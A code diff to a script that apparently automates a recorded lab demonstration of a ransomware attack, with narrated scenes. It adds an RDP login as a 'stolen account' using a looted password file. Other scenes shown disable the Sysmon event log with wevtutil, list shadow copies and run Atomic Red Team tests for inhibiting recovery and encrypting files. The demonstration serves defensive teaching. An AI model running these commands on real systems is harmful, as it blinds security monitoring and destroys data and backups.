@@ -67,6 +67,14 @@ def rdp(lines, hold=3.5, settle=0.8):
     return out
 
 
+def connect_rdp():
+    """Open a fresh Remote Desktop to the file server as the stolen account (off camera)."""
+    return hidden([{"do": "sh", "cmd": "wmctrl -c FreeRDP"}, {"do": "wait", "s": 3},
+                   {"do": "focus", "win": KALI, "where": "body"}, {"do": "key", "keys": "ctrl+l"},
+                   {"do": "type", "text": "xfreerdp /v:192.168.56.132 /d:LAB /u:n.salem /p:\"$(cat ~/.loot/lab)\" /cert:ignore /size:1600x840 >/dev/null 2>&1 &"},
+                   {"do": "key", "keys": "Return"}, {"do": "wait", "s": 55}]) + [{"do": "rdp_shell"}]
+
+
 def atomic(test, hold=8, args=""):
     technique, number = test.split("-")
     return rdp([f"Invoke-AtomicTest {technique} -TestNumbers {number}{args}"], hold=hold)
@@ -192,7 +200,8 @@ def s05_hold():
 
 
 def s06_dark():
-    b = red("Someone is watching", "Before the blow, he blinds the room. First the sensor's own log.")
+    b = connect_rdp()
+    b += red("Someone is watching", "Before the blow, he blinds the room. First the sensor's own log.")
     b += rdp(["cls", "wevtutil sl Microsoft-Windows-Sysmon/Operational /e:false",
               "wevtutil gl Microsoft-Windows-Sysmon/Operational | Select-Object -First 3"], hold=5)
     b += red("Someone is watching", "Then the courier that carries every log to the SIEM.")
@@ -204,7 +213,7 @@ def s06_dark():
 
 def s07_blow():
     b = red("No way back", "First the way home: the copies the company would recover from.")
-    b += rdp(["cls", "vssadmin list shadows | Select-String 'Copy ID'"], hold=4) + atomic("T1490-1", hold=9)
+    b += rdp(["cls", "vssadmin list shadows | Select-String 'Copy ID'"], hold=4) + atomic("T1490-1", hold=9, args=" -GetPrereqs")
     b += rdp(["vssadmin list shadows | Select-Object -Last 1"], hold=5)
     b += red("The blow", "One hundred files with the .akira ending, and a letter on the desktop.")
     b += rdp(["cls"], hold=1) + atomic("T1486-10", hold=16)
@@ -270,7 +279,8 @@ def s10_open():
 
 
 def s11_again():
-    b = hidden([{"do": "rdp_shell"}] + rdp(["1..100 | % { Remove-Item C:\\test.$_.akira -EA 0 }; vssadmin create shadow /for=C:", "cls"], hold=10))
+    b = connect_rdp()
+    b += hidden(rdp(["1..100 | % { Remove-Item C:\\test.$_.akira -EA 0 }; vssadmin create shadow /for=C:", "cls"], hold=10))
     b += red("He comes back", "He has read the same rules we have. This time he breaks the words themselves.")
     b += rdp([QUOTED], hold=7)
     b += sysmon("vssadmin \"/oldest /quiet\"")
